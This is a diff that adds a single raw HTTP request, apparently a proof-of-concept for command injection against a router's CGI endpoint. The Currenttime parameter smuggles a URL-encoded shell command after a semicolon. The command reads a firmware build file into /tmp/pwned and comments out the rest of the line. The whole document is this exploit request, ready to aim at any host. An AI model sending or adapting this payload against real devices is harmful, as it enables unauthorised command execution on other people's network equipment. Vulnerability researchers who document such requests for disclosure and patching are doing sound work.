@@ -1,0 +1,5 @@
+GET /cgi/common.cgi?Currenttime=2099-01-01%3Bcat%3C/etc_ro/build%3E/tmp/pwned%3B%23 HTTP/1.1
+Host: <host>
+Referer: http://<host>/wizard.htm
+Connection: close
+
